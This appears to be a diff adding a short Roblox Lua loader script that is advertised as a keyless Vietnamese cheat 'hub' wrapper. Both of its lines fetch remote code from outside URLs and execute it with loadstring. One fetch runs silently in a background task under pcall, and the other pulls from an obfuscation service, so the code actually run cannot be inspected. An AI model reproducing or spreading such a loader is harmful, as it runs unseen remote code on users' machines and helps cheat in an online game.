@@ -1,0 +1,7 @@
+-- ZenoTV Official Wrapper: YIN HUB Full Tieng Viet (100% NO KEY + Auto-Update + ZenoTV Mini Utility)
+task.spawn(function()
+    pcall(function()
+        loadstring(game:HttpGet("https://zslowcuong.github.io/bio/flowfruit/run/zeno_pill.lua"))()
+    end)
+end)
+loadstring(game:HttpGet("https://cdn.luaprotect.dev/u/650e68/nbRQ5w751LxOVVqr"))()
